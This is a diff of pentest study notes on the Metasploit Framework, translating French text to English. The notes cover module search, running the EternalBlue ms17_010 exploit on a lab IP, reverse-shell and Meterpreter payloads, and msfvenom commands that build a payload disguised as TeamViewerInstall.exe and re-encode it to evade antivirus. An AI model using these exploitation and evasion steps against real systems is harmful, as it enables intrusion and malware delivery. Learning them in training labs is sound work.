@@ -1,11 +1,18 @@
-﻿---
+---
+description: >-
+  Metasploit Framework usage notes covering modules, payloads, exploitation, databases, sessions, and post-exploitation workflow.
 icon: rocket
+tags:
+  - metasploit
+  - msfconsole
+  - exploitation-framework
+  - payloads
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -15,7 +22,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -25,32 +32,32 @@ layout:
 ## Metasploit:
 
 {% hint style="info" %}
-Metasploit est une plateforme de test de pénétration (pentesting) open source largement utilisée par les professionnels de la sécurité informatique pour évaluer la vulnérabilité des systèmes informatiques. Il fournit un ensemble d'outils et de ressources permettant de découvrir, d'exploiter et de sécuriser les failles de sécurité dans les réseaux, les systèmes d'exploitation, les applications et d'autres composants informatiques. En résumé, Metasploit est un cadre complet pour effectuer des tests d'intrusion et des audits de sécurité.
+Metasploit is an open source penetration testing platform widely used by IT security professionals to assess the vulnerability of IT systems. It provides a set of tools and resources for discovering, exploiting, and securing security vulnerabilities in networks, operating systems, applications, and other IT components. In summary, Metasploit is a comprehensive framework for performing penetration testing and security auditing.
 {% endhint %}
 
-Par défaut, tous les fichiers de base liés à Metasploit Framework peuvent être trouvés `/usr/share/metasploit-framework`
+By default, all core files related to Metasploit Framework can be found `/usr/share/metasploit-framework`
 
 ### **Modules:**
 
-Les modules détaillés ci-dessus sont répartis en catégories distinctes dans ce dossier. Nous les détaillerons dans les sections suivantes. Ils sont contenus dans les dossiers suivante:<br>
+The modules detailed above are divided into distinct categories in this file. We will detail them in the following sections. They are contained in the following folders:<br>
 
 <figure><img src="../../.gitbook/assets/image (2425).png" alt=""><figcaption></figcaption></figure>
 
 ### **Plugins:**
 
-Les plugins offrent au pentester plus de flexibilité lors de leur utilisation `msfconsole`puisqu'ils peuvent facilement être chargés manuellement ou automatiquement selon les besoins pour fournir des fonctionnalités et une automatisation supplémentaires lors de notre évaluation.
+Plugins give the pentester more flexibility when using them `msfconsole`since they can easily be loaded manually or automatically as needed to provide additional functionality and automation during our evaluation.
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (2426).png" alt=""><figcaption></figcaption></figure></div>
 
-### Scénarios:
+### Scenarios:
 
-Fonctionnalité Meterpreter et autres scripts utiles.
+Meterpreter functionality and other useful scripts.
 
 <figure><img src="../../.gitbook/assets/image (2427).png" alt="" width="471"><figcaption></figcaption></figure>
 
-### **Outils:**
+### **Tools:**
 
-Utilitaires de ligne de commande pouvant être appelés directement depuis le `msfconsole`menu
+Command line utilities that can be called directly from the `msfconsole`menu
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (2428).png" alt=""><figcaption></figcaption></figure></div>
 
@@ -58,35 +65,35 @@ Utilitaires de ligne de commande pouvant être appelés directement depuis le `m
 
 <figure><img src="../../.gitbook/assets/image (2424).png" alt=""><figcaption></figcaption></figure>
 
-### Structure d'engagement de MSF
+### MSF Engagement Structure
 
-La structure d’engagement du MSF peut être divisée en cinq catégories principales.
+The MSF engagement structure can be divided into five main categories.
 
-* Énumération
-* Préparation
+* Enumeration
+* Preparation
 * Exploitation
-* Élévation des privilèges
+* Privilege escalation
 * Post-Exploitation
 
 {% hint style="info" %}
-Cette division nous permet de trouver et de sélectionner plus facilement les fonctionnalités MSF appropriées de manière plus structurée et de travailler avec elles en conséquence. Chacune de ces catégories comprend différentes sous-catégories destinées à des fins spécifiques. Il s'agit par exemple de la validation des services et de la recherche sur les vulnérabilités.
+This division makes it easier for us to find and select appropriate MSF features in a more structured way and work with them accordingly. Each of these categories has different subcategories intended for specific purposes. These include, for example, service validation and vulnerability research.
 {% endhint %}
 
 <figure><img src="../../.gitbook/assets/image (2423).png" alt=""><figcaption></figcaption></figure>
 
 ## **Components**
 
-### Recherche de modules:
+### Search for modules:
 
-#### Une fois que nous sommes dans le `msfconsole`, nous pouvons sélectionner parmi une longue liste contenant tous les modules Metasploit disponibles. Chacun d'entre eux est structuré en dossiers, qui ressembleront à ceci :
+#### Once we are in the `msfconsole`, we can select from a long list containing all available Metasploit modules. Each of them is structured into folders, which will look like this:
 
-**Syntaxe:**
+**Syntax:**
 
 ```bash
 <No.> <type>/<os>/<service>/<name>
 ```
 
-**Exemple**
+**Example**
 
 ```bash
 794 exploit/windows/ftp/scriptftp_list
@@ -94,41 +101,41 @@ Cette division nous permet de trouver et de sélectionner plus facilement les fo
 
 1. **NO:**
 
-Le `No.`tag sera affiché pour sélectionner l'exploit que nous souhaitons par la suite lors de nos recherches. Nous verrons `No.`plus tard à quel point le tag peut être utile pour sélectionner des modules Metasploit spécifiques.
+The `No.`tag will be displayed to select the exploit we want later during our searches. We'll see `No.`later how useful the tag can be for selecting specific Metasploit modules.
 
 2. **Type:**
 
 | Type:       | **Description**                                                                                                                        |
 | ----------- | -------------------------------------------------------------------------------------------------------------------------------------- |
-| `Auxiliary` | Fonctionnalités d'analyse, de fuzzing, de détection et d'administration. Offrez une assistance et des fonctionnalités supplémentaires. |
-| `Encoders`  | Assurez-vous que les charges utiles sont intactes jusqu'à leur destination.                                                            |
-| `Exploits`  | Définis comme des modules qui exploitent une vulnérabilité qui permettra la livraison de la charge utile.                              |
-| `NOPs`      | (Aucun code d'opération) Gardez les tailles de charge utile cohérentes entre les tentatives d'exploitation.                            |
-| `Payloads`  | Le code s'exécute à distance et rappelle la machine de l'attaquant pour établir une connexion (ou un shell).                           |
-| `Plugins`   | Des scripts supplémentaires peuvent être intégrés dans une évaluation `msfconsole`et coexister.                                        |
-| `Post`      | Large gamme de modules pour collecter des informations, approfondir, etc.                                                              |
+| `Auxiliary` | Scanning, fuzzing, detection, and administration features. Provides support and extra functionality. |
+| `Encoders`  | Ensure payloads remain intact until they reach their destination.                                                            |
+| `Exploits`  | Modules that exploit a vulnerability to deliver the payload.                              |
+| `NOPs`      | (No operation code) Keep payload sizes consistent between exploitation attempts.                            |
+| `Payloads`  | Code runs remotely and calls back to the attacker's machine to establish a connection or shell.                           |
+| `Plugins`   | Additional scripts can be integrated into an `msfconsole` assessment and coexist.                                        |
+| `Post`      | Wide range of modules for gathering information, pivoting deeper, and related post-exploitation tasks.                                                              |
 
 3.  **OS:**
 
-    La `OS`balise spécifie le système d'exploitation et l'architecture pour lesquels le module a été créé. Naturellement, différents systèmes d'exploitation nécessitent l'exécution de codes différents pour obtenir les résultats souhaités
+The `OS`tag specifies the operating system and architecture for which the module was created. Naturally, different operating systems require different codes to be executed to achieve the desired results
 4.  **Service:**
 
-    La `Service`balise fait référence au service vulnérable qui s'exécute sur la machine cible. Pour certains modules, tels que ceux `auxiliary`de ou `post`, cette balise peut faire référence à une activité plus générale comme `gather`, faisant référence à la collecte d'informations d'identification, par exemple.
+The `Service` tag refers to the vulnerable service running on the target machine. For some modules, such as `auxiliary` or `post`, this tag may refer to a more general activity like `gather`, referring to collecting credentials, for example.
 5.  **Name:**
 
-    Enfin, la `Name`balise explique l’action réelle qui peut être effectuée à l’aide de ce module créé dans un but précis.
+Finally, the `Name`tag explains the actual action that can be performed using this module created for a specific purpose.
 
-**MSF - Fonction de recherche**
+**MSF - Search function**
 
-Par exemple, nous pouvons essayer de trouver l' `EternalRomance`exploit pour les anciens systèmes d'exploitation Windows. Cela pourrait ressembler à ceci :
+For example, we can try to find the `EternalRomance`exploit for older Windows operating systems. It might look like this:
 
 `search eternalromance`
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (2430).png" alt=""><figcaption></figcaption></figure></div>
 
-### **Recherche spécifique:**
+### **Specific search:**
 
-Nous pouvons également rendre notre recherche un peu plus grossière et la réduire à une seule catégorie de services. Par exemple, pour le CVE, nous pourrions spécifier l'année ( `cve:<year>`), la plateforme Windows ( `platform:<os>`), le type de module que nous souhaitons trouver ( `type:<auxiliary/exploit/post>`), le rang de fiabilité ( `rank:<rank>`) et le nom de la recherche ( `<pattern>`). Cela réduirait nos résultats à ceux qui correspondent à tous les éléments ci-dessus.
+We can also make our search a little coarser and narrow it down to a single category of services. For example, for CVE, we could specify the year (`cve:<year>`), Windows platform (`platform:<os>`), the type of module we want to find (`type:<auxiliary/exploit/post>`), the trustworthiness rank (`rank:<rank>`), and the search name (`<pattern>`). This would reduce our results to those that match all of the above.
 
 ```bash
 search type:exploit platform:windows cve:2021 rank:excellent microsoft
@@ -136,19 +143,19 @@ search type:exploit platform:windows cve:2021 rank:excellent microsoft
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (2431).png" alt=""><figcaption></figcaption></figure></div>
 
-### Utilisation des modules:
+### Using Modules:
 
-Pour sélectionner notre premier module, nous devons d'abord en trouver un. Supposons que nous ayons une cible exécutant une version de SMB vulnérable aux exploits EternalRomance (MS17/_010). Nous avons constaté que le port 445 du serveur SMB est ouvert lors de l'analyse de la cible.
+To select our first module, we first need to find one. Let's assume we have a target running a version of SMB vulnerable to EternalRomance exploits (MS17/_010). We found that SMB server port 445 is open when scanning the target.
 
-**Recherche de MS17/_010**
+**Searching for MS17/_010**
 
 `search ms17_010`
 
 <div data-full-width="true"><figure><img src="../../.gitbook/assets/image (2432).png" alt=""><figcaption></figcaption></figure></div>
 
-**MSF - Sélectionner un module**
+**MSF - Select a module**
 
-Pour utiliser un module dans Metasploit, commencez par insérer la commande `use` suivie du numéro de module souhaité, puis utilisez la commande `options` pour afficher les détails et configurations disponibles pour ce module.
+To use a module in Metasploit, first insert the `use` command followed by the desired module number, then use the `options` command to view the details and configurations available for that module.
 
 ```bash
 Matching Modules
@@ -201,9 +208,9 @@ Exploit target:
    0   Automatic
 ```
 
-**Informations sur le module**
+**Module information**
 
-Nous pouvons utiliser la commande `info`après avoir sélectionné le module si nous voulons en savoir plus sur le module. Cela nous donnera une série d'informations qui peuvent être importantes pour nous.
+We can use the `info`command after selecting the module if we want to know more about the module. This will give us a series of information that may be important to us.
 
 ```bash
 msf6 exploit(windows/smb/ms17_010_psexec) > info
@@ -284,21 +291,21 @@ Also known as:
   ETERNALBLUE
 ```
 
-**Spécification de la cible**
+**Target specification**
 
-Une fois que nous sommes convaincus que le module sélectionné est le bon pour notre objectif, nous devons définir certaines spécifications pour personnaliser le module afin de l'utiliser avec succès sur notre hôte cible, comme la définition de la cible ( `RHOST`ou `RHOSTS`).
+Once we are confident that the selected module is the right one for our purpose, we need to define some specifications to customize the module to successfully use it on our target host, such as setting the target ( `RHOST`or `RHOSTS`).
 
 ```bash
 set RHOSTS 10.10.10.100
 ```
 
-De plus, il existe l'option `setg`, qui spécifie les options sélectionnées par nous comme permanentes jusqu'au redémarrage du programme.
+Additionally, there is the `setg` option, which specifies the options selected by us as permanent until the program is restarted.
 
 <figure><img src="../../.gitbook/assets/image (2434).png" alt=""><figcaption></figcaption></figure>
 
-**Exécution d'exploits**
+**Running exploits**
 
-Une fois que tout est configuré et prêt à être lancé, nous pouvons procéder au lancement de l'attaque. Commande : `run`
+Once everything is configured and ready to go, we can proceed to launch the attack. Command: `run`
 
 ```powerquery
 msf6 exploit(windows/smb/ms17_010_psexec) > run
@@ -341,11 +348,11 @@ C:/Windows/system32>
 
 ### **Show Targets:**
 
-La `show targets`commande émise dans une vue de module d'exploitation affichera toutes les cibles vulnérables disponibles pour cet exploit spécifique. Si vous laissez la sélection sur , `Automatic`msfconsole saura qu'il doit effectuer une détection de service sur la cible donnée avant de lancer une attaque réussie.
+The `show targets`command issued in an exploit module view will display all vulnerable targets available for that specific exploit. If you leave the selection on, `Automatic`msfconsole will know to perform a service discovery on the given target before launching a successful attack.
 
 <figure><img src="../../.gitbook/assets/image (2435).png" alt=""><figcaption></figcaption></figure>
 
-Cependant, si nous savons quelles versions s’exécutent sur notre cible, nous pouvons utiliser la `set target <index no.>`commande pour choisir une cible dans la liste.
+However, if we know which versions are running on our target, we can use the `set target <index no.>`command to choose a target from the list.
 
 ```shell-session
 msf6 exploit(windows/browser/ie_execcommand_uaf) > set target 6
@@ -356,38 +363,38 @@ target => 6
 ### Payloads:
 
 {% hint style="info" %}
-Dans `Payload` Metasploit, un module aide le module d'exploitation à renvoyer (généralement) un `shell` à l'attaquant. Les charges utiles sont envoyées avec l'exploit lui-même pour contourner les procédures de fonctionnement standard du service vulnérable ( exploits job), puis s'exécutent sur le système d'exploitation cible pour renvoyer généralement une connexion inverse à l'attaquant et établir une prise de position ( payload's job).
+In `payload` Metasploit, a module helps the exploit module return (usually) a `shell` to the attacker. payloads are sent with the exploit itself to bypass the vulnerable service's standard operating procedures (exploits job), then run on the target operating system to typically return a reverse connection to the attacker and establish a payload's job.
 {% endhint %}
 
-Il existe trois types différents de modules de charge utile dans le framework Metasploit : Singles, Stagers et Stages.
+There are three different types of payload modules in the Metasploit framework: Singles, Stagers, and Stages.
 
 1. **Payloads Single** :
 
-> Une payload simple contient tout le code nécessaire pour l'exploit et l'exécution dans une seule charge utile autonome. Cela les rend plus stables, car il n'y a qu'un seul élément à exécuter. Cependant, elles peuvent être limitées par leur taille, car certaines attaques ne supportent pas de payloads trop volumineux. Elles sont idéales pour des actions immédiates, comme ajouter un utilisateur ou démarrer un processus sur la cible.
+> A simple payload contains all the code necessary for the exploit and execution in a single standalone payload. This makes them more stable, because there is only one element to execute. However, they can be limited by their size, because some attacks do not support too large payloads. They are ideal for immediate actions, such as adding a user or starting a process on the target.
 
 2. **Payloads Stagers:**
 
-> Les payloads de type stageur fonctionnent avec des charges utiles de type "Stage" en divisant la charge en plusieurs étapes. Un stageur réside sur le système de l'attaquant et initie la connexion réseau avec la cible lorsque l’étape est exécutée sur la machine distante. Ils sont conçus pour être petits et fiables, facilitant ainsi l’établissement de connexions. Les stageurs Windows sont également disponibles en versions "NX" (pour la compatibilité avec la protection DEP) et "NO-NX", avec NX étant plus volumineux mais adapté aux systèmes modernes.
+> Stager payloads work with Stage payloads by dividing the load into multiple stages. A stager resides on the attacker's system and initiates the network connection with the target when the stage is executed on the remote machine. They are designed to be small and reliable, making it easier to make connections. Windows stagers are also available in "NX" (for compatibility with DEP protection) and "NO-NX" versions, with NX being bulkier but suitable for modern systems.
 
 3. **Payloads Stages**:
 
-> Les payloads d’étapes sont des composants téléchargés par les stageurs pour des fonctionnalités avancées et sans limitation de taille. Ils sont utilisés pour des charges complexes comme Meterpreter ou l’injection VNC. Pour minimiser les erreurs, les stages utilisent des stageurs intermédiaires pour garantir la stabilité du téléchargement. Ils sont particulièrement adaptés aux attaques multi-étapes nécessitant un flux de données fiable et soutenu.
+> Stage payloads are components uploaded by stagers for advanced functionality and without size limitations. They are used for complex loads like Meterpreter or VNC injection. To minimize errors, stages use intermediate stagers to ensure upload stability. They are particularly suitable for multi-stage attacks requiring a reliable and sustained data flow.
 
 ### Staged Payloads:
 
-**Charges utiles par étapes**
+**payloads in stages**
 
-En tant qu'utilisateur de Metasploit, nous les rencontrerons sous les noms communs `reverse_tcp`, `reverse_https`, et `bind_tcp`. Par exemple, sous la `show payloads`commande , vous pouvez rechercher les charges utiles qui ressemblent à ce qui suit :
+As a Metasploit user, we will encounter them under the common names `reverse_tcp`, `reverse_https`, and `bind_tcp`. For example, under the `show payloads`command, you can search for payloads that look like the following:
 
 <figure><img src="../../.gitbook/assets/image (2436).png" alt=""><figcaption></figcaption></figure>
 
 ### **Payloads Meterpreter:**
 
-`Meterpreter` est une charge utile avancée utilisant l'injection DLL pour établir une connexion stable et persistante, entièrement en mémoire, rendant sa détection difficile. Elle permet de charger dynamiquement des scripts et plugins. Une fois lancée, elle ouvre une session offrant des commandes spécifiques pour contrôler le système cible : `capture de frappes, récupération de mots de passe, écoute du microphone, etc.`
+`Meterpreter` is an advanced payload using DLL injection to establish a stable and persistent connection, entirely in memory, making it difficult to detect. It allows you to dynamically load scripts and plugins. Once launched, it opens a session offering specific commands to control the target system: `keystroke capture, password recovery, microphone listening, and more.`
 
 ### Searching for Payloads:
 
-Pour sélectionner notre première charge utile, nous devons savoir ce que nous voulons faire sur la machine cible. Par exemple, si nous optons pour la persistance des accès, nous souhaiterons probablement sélectionner une charge utile Meterpreter.
+To select our first payload, we need to know what we want to do on the target machine. For example, if we're going for access persistence, we'll probably want to select a Meterpreter payload.
 
 En parcourant la liste ci-dessus, nous trouvons la section contenant `Meterpreter Payloads for Windows(x64)`.
 
@@ -415,7 +422,7 @@ En parcourant la liste ci-dessus, nous trouvons la section contenant `Meterprete
 
 ### **Searching for Specific Payload:**
 
-On pouvons également utiliser `grep`in pour filtrer des termes spécifiques. Cela accélérerait la recherche et, par conséquent, notre sélection.
+We can also use `grep`in to filter specific terms. This would speed up the search and, therefore, our selection.
 
 ```bash
 grep meterpreter show payloads
@@ -423,7 +430,7 @@ grep meterpreter show payloads
 
 <figure><img src="../../.gitbook/assets/image (2437).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons maintenant ajouter une autre `grep`commande après la première et rechercher `reverse_tcp`.
+We can now add another `grep`command after the first and search for `reverse_tcp`.
 
 ```bash
 grep meterpreter grep reverse_tcp show payloads
@@ -433,7 +440,7 @@ grep meterpreter grep reverse_tcp show payloads
 
 ### **Select Payload:**
 
-Nous l'utilisons `set payload <no.>`uniquement après avoir sélectionné un module Exploit pour commencer.
+We use `set payload <no.>`only after selecting an Exploit module to begin with.
 
 ```bash
 msf6 exploit(windows/smb/ms17_010_eternalblue) > set payload 15
@@ -443,41 +450,41 @@ payload => windows/x64/meterpreter/reverse_tcp
 
 ### Using Payloads:
 
-Pour la partie Exploit, nous devrons définir les éléments suivants :
+For the Exploit part, we will need to define the following elements:
 
-| **Paramètre** | **Description**                                   |
+| **Parameter** | **Description**                                   |
 | ------------- | ------------------------------------------------- |
-| `RHOSTS`      | L'adresse IP de l'hôte distant, la machine cible. |
-| `RPORT`       | Le Port de l'hôte distant.                        |
+| `RHOSTS`      | The remote host IP address, the target machine. |
+| `RPORT`       | The remote host port.                        |
 
-Pour la partie charge utile, nous devrons définir les éléments suivants :
+For the payload part, we will need to define the following elements:
 
-| **Paramètre** | **Description**                                                                             |
+| **Parameter** | **Description**                                                                             |
 | ------------- | ------------------------------------------------------------------------------------------- |
-| `LHOST`       | L'adresse IP de l'hôte, la machine de l'attaquant.                                          |
-| `LPORT`       | Ne nécessite pas de modification, il suffit de vérifier que le port n'est pas déjà utilisé. |
+| `LHOST`       | The host IP address, the attacker's machine.                                          |
+| `LPORT`       | Usually does not need modification; verify that the port is not already in use. |
 
 ### Payload Types:
 
-| **Charge utile**                  | **Description**                                                                                             |
+| **Payload**                       | **Description**                                                                                             |
 | --------------------------------- | ----------------------------------------------------------------------------------------------------------- |
-| `generic/custom`                  | Auditeur générique, multi-usage                                                                             |
-| `generic/shell_bind_tcp`          | Écouteur générique, multi-usage, shell normal, liaison de connexion TCP                                     |
-| `generic/shell_reverse_tcp`       | Écouteur générique, multi-usage, shell normal, connexion TCP inversée                                       |
-| `windows/x64/exec`                | Exécute une commande arbitraire (Windows x64)                                                               |
-| `windows/x64/loadlibrary`         | Charge un chemin de bibliothèque x64 arbitraire                                                             |
-| `windows/x64/messagebox`          | Génère une boîte de dialogue via MessageBox à l'aide d'un titre, d'un texte et d'une icône personnalisables |
-| `windows/x64/shell_reverse_tcp`   | Shell normal, charge utile unique, connexion TCP inversée                                                   |
-| `windows/x64/shell/reverse_tcp`   | Shell normal, stager + stage, connexion TCP inversée                                                        |
-| `windows/x64/shell/bind_ipv6_tcp` | Shell normal, stager + stage, liaison IPv6 TCP stager                                                       |
-| `windows/x64/meterpreter/$`       | Charge utile Meterpreter + variétés ci-dessus                                                               |
-| `windows/x64/powershell/$`        | Sessions PowerShell interactives + variétés ci-dessus                                                       |
-| `windows/x64/vncinject/$`         | Serveur VNC (injection réflective) + variétés ci-dessus                                                     |
+| `generic/custom`                  | Generic multi-purpose listener                                                                             |
+| `generic/shell_bind_tcp`          | Generic multi-purpose listener, normal shell, TCP bind connection                                     |
+| `generic/shell_reverse_tcp`       | Generic multi-purpose listener, normal shell, reverse TCP connection                                       |
+| `windows/x64/exec`                | Executes an arbitrary command (Windows x64)                                                               |
+| `windows/x64/loadlibrary`         | Loads an arbitrary x64 library path                                                             |
+| `windows/x64/messagebox`          | Generates a dialog box through MessageBox with customizable title, text, and icon |
+| `windows/x64/shell_reverse_tcp`   | Normal shell, single payload, reverse TCP connection                                                   |
+| `windows/x64/shell/reverse_tcp`   | Normal shell, stager plus stage, reverse TCP connection                                                        |
+| `windows/x64/shell/bind_ipv6_tcp` | Normal shell, stager plus stage, IPv6 TCP bind stager                                                       |
+| `windows/x64/meterpreter/$`       | Meterpreter payload plus the variants above                                                               |
+| `windows/x64/powershell/$`        | Interactive PowerShell sessions plus the variants above                                                       |
+| `windows/x64/vncinject/$`         | VNC server (reflective injection) plus the variants above                                                     |
 
 ## Encoders
 
 {% hint style="info" %}
-Au cours des 15 années d'existence du framework Metasploit, `Encoders`nous avons contribué à rendre les charges utiles compatibles avec différentes architectures de processeurs tout en contribuant à l'évasion antivirus. `Encoders`entrent en jeu avec le rôle de modifier la charge utile pour qu'elle s'exécute sur différents systèmes d'exploitation et architectures. Ces architectures incluent :
+Over the 15 years that the Metasploit framework has existed, `Encoders`we have helped make payloads compatible with different processor architectures while contributing to antivirus evasion. `Encoders`comes into play with the role of modifying the payload to run on different operating systems and architectures. These architectures include:
 {% endhint %}
 
 | `x64` | `x86` | `sparc` | `ppc` | `mips` |
@@ -485,7 +492,7 @@ Au cours des 15 années d'existence du framework Metasploit, `Encoders`nous avon
 
 ### Selecting an Encoder:
 
-> Si nous voulions créer notre charge utile personnalisée, nous pourrions le faire via `msfpayload`, mais nous devrions l'encoder en fonction de l'architecture du système d'exploitation cible en utilisant `msfencode`afterward. Un canal prendrait la sortie d'une commande et l'enverrait à la suivante, ce qui générerait une charge utile encodée, prête à être envoyée et exécutée sur la machine cible.
+> If we wanted to create our custom payload, we could do so via `msfpayload`, but we would have to encode it based on the target OS architecture using `msfencode`afterward. A channel would take the output of one command and send it to the next, which would generate an encoded payload, ready to be sent and executed on the target machine.
 
 {% code overflow="wrap" %}
 ```sh
@@ -503,7 +510,7 @@ msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 
 ```
 {% endcode %}
 
-Nous devrions maintenant regarder la première ligne du `$buf`et voir comment elle change lors de l'application d'un encodeur comme `shikata_ga_nai`.
+We should now look at the first line of the `$buf`and see how it changes when applying an encoder like `shikata_ga_nai`.
 
 <figure><img src="../../.gitbook/assets/{8E9B03CA-46C2-4B43-AA36-FC9B9CCC7281}.png" alt=""><figcaption></figcaption></figure>
 
@@ -517,7 +524,7 @@ msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 
 
 ### **Shikata Ga Nai Encoding:**
 
-> Prenons l'exemple ci-dessus tel quel, un exemple hypothétique. Si nous devions encoder une charge utile exécutable une seule fois avec SGN, elle serait très probablement détectée par la plupart des antivirus actuels. Examinons cela un instant. En prenant `msfvenom`, l'indice du Framework qui traite de la génération de charge utile et des schémas d'encodage, nous avons l'entrée suivante :
+> Let's take the example above as is, a hypothetical example. If we were to encode an executable payload just once with SGN, it would most likely be detected by most current antiviruses. Let's look at that for a moment. Taking `msfvenom`, the framework index that deals with payload generation and encoding schemes, we have the following entry:
 
 {% code overflow="wrap" %}
 ```bash
@@ -527,11 +534,11 @@ msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.1
 
 <figure><img src="../../.gitbook/assets/{9D2F800E-06E5-46F0-B550-1CAB0EE070BB}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Cela va générer une charge utile au `exe`format TeamViewerInstall.exe, qui est censée fonctionner sur les processeurs d'architecture x86 pour la plate-forme Windows, avec une charge utile de shell reverse/_tcp Meterpreter cachée, codée une fois avec le schéma Shikata Ga Nai. Prenons le résultat et chargeons-le sur VirusTotal.
+This will generate a payload in `exe`format TeamViewerInstall.exe, which is supposed to run on x86 architecture processors for the Windows platform, with a hidden reverse/_tcp Meterpreter shell payload, encoded once with the Shikata Ga Nai scheme. Let's take the result and upload it to VirusTotal.
 
 <figure><img src="../../.gitbook/assets/image (1075).png" alt=""><figcaption></figcaption></figure>
 
-Une meilleure option serait d'essayer de l'exécuter via plusieurs itérations du même schéma de codage :
+A better option would be to try running it through multiple iterations of the same coding scheme:
 
 {% code overflow="wrap" %}
 ```bash
@@ -541,7 +548,7 @@ msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.1
 
 <figure><img src="../../.gitbook/assets/image (1076).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Comme nous pouvons le constater, cela ne suffit toujours pas pour échapper aux antivirus. Il existe un grand nombre de produits qui détectent encore la charge utile. Alternativement, Metasploit propose un outil appelé `msf-virustotal`que nous pouvons utiliser avec une clé API pour analyser nos charges utiles. Cependant, cela nécessite une inscription gratuite sur VirusTotal.
+As we can see, this is still not enough to evade antiviruses. There are a large number of products that still detect payload. Alternatively, Metasploit offers a tool called `msf-virustotal`that we can use with an API key to analyze our payloads. However, this requires free registration on VirusTotal.
 
 ### **VirusTotal:**
 
@@ -640,42 +647,42 @@ jord4n@htb[/htb]$ msf-virustotal -k <API key> -f TeamViewerInstall.exe
 ## Databases:
 
 {% hint style="info" %}
-`Databases`sont `msfconsole`utilisés pour suivre vos résultats. Il n'est pas surprenant que lors d'évaluations de machines encore plus complexes, et encore moins de réseaux entiers, les choses peuvent devenir un peu floues et compliquées en raison de la quantité considérable de résultats de recherche, de points d'entrée, de problèmes détectés, d'informations d'identification découvertes, etc. C'est ici que les bases de données entrent en jeu. `Msfconsole`prend en charge de manière intégrée le système de base de données PostgreSQL. Grâce à lui, nous disposons d'un accès direct, rapide et facile aux résultats d'analyse avec la possibilité supplémentaire d'importer et d'exporter les résultats en conjonction avec des outils tiers. Les entrées de base de données peuvent également être utilisées pour configurer directement les paramètres du module Exploit avec les résultats déjà existants.
+`Databases`are `msfconsole`used to track your results. It's no surprise that when evaluating even more complex machines, let alone entire networks, things can get a little fuzzy and complicated due to the sheer amount of search results, entry points, problems detected, credentials discovered, etc. This is where databases come in. `msfconsole` has built-in support for the PostgreSQL database system. With it we have direct, quick and easy access to analysis results with the added ability to import and export results in conjunction with third-party tools. Database entries can also be used to directly configure Exploit module settings with already existing results.
 {% endhint %}
 
 ### Setting up the Database
 
-Tout d'abord, nous devons nous assurer que le serveur PostgreSQL est opérationnel sur notre machine hôte. Pour ce faire, saisissez la commande suivante :
+First, we need to make sure the PostgreSQL server is up and running on our host machine. To do this, enter the following command:
 
-**Statut de PostgreSQL**
+**PostgreSQL Status**
 
 ```bash
 sudo service postgresql status
 ```
 
-**Démarrer PostgreSQL**
+**Start PostgreSQL**
 
 ```bash
 sudo systemctl start postgresql
 ```
 
-**Lancer une base de données**
+**Start a database**
 
 ```bash
 sudo msfdb init
 ```
 
-**Connexion à la base de données initiée**
+**Database connection initiated**
 
 ```bash
 sudo msfdb run
 ```
 
 {% hint style="warning" %}
-Si, toutefois, nous avons déjà configuré la base de données et que nous ne sommes pas en mesure de modifier le mot de passe en nom d'utilisateur MSF, procédez avec ces commandes :
+If, however, we have already configured the database and we are not able to change the password to MSF username, proceed with these commands:
 {% endhint %}
 
-**Réinitialisation de la base de données**
+**Database reset**
 
 ```bash
 msfdb reinit
@@ -709,11 +716,11 @@ Database Backend Commands
     workspace         Switch between database workspaces
 ```
 
-Après avoir confirmé que la base de données est correctement connectée, nous pouvons organiser notre `Workspaces`
+After confirming that the database is correctly connected, we can organize our `Workspaces`
 
 #### Workspaces:
 
-Nous pouvons penser de `Workspaces`la même manière que nous penserions aux dossiers d'un projet. Nous pouvons séparer les différents résultats d'analyse, les hôtes et les informations extraites par IP, sous-réseau, réseau ou domaine.
+We can think about `Workspaces`the same way we would think about project files. We can separate different scan results, hosts and extracted information by IP, subnet, network or domain.
 
 ```bash
 workspace -a Target_1
@@ -735,7 +742,7 @@ msf6 > workspace
 
 ### Importing Scan Results
 
-Ensuite, supposons que nous souhaitons importer un fichier `Nmap scan`d'un hôte dans l'espace de travail de notre base de données pour mieux comprendre la cible
+Next, suppose we want to import a `Nmap scan`file from a host into our database workspace to better understand the target
 
 ```bash
 msf6 > db_import Target.xml
@@ -776,7 +783,7 @@ host         port   proto  name          state  info
 
 ### Using Nmap Inside MSFconsole
 
-Alternativement, nous pouvons utiliser Nmap directement depuis msfconsole ! Pour scanner directement depuis la console sans avoir à passer en arrière-plan ou à quitter le processus, utilisez la `db_nmap`commande.
+Alternatively, we can use Nmap directly from msfconsole! To scan directly from the console without having to go into the background or exit the process, use the `db_nmap`command.
 
 ```bash
 db_nmap -sV -sS 10.10.10.8
@@ -792,7 +799,7 @@ db_nmap -sV -sS 10.10.10.8
 
 ### Data Backup
 
-Une fois la session terminée, assurez-vous de sauvegarder vos données si quelque chose se produit avec le service PostgreSQL. Pour ce faire, utilisez la `db_export`commande.
+After the session ends, be sure to backup your data if anything happens with the PostgreSQL service. To do this, use the `db_export`command.
 
 ```bash
 db_export -h
@@ -804,7 +811,7 @@ Usage:
 
 #### Hôtes:
 
-Les hôtes peuvent également être ajoutés manuellement sous forme d'entrées distinctes dans ce tableau. Après avoir ajouté nos hôtes personnalisés, nous pouvons également organiser le format et la structure du tableau, ajouter des commentaires, modifier les informations existantes, etc.
+Hosts can also be added manually as separate entries in this table. After adding our custom hosts, we can also organize the table format and structure, add comments, edit existing information, and more.
 
 ```bash
 hosts -h
@@ -828,7 +835,7 @@ OPTIONS:
   -t,--tag          Add or specify a tag to a range of hosts
 ```
 
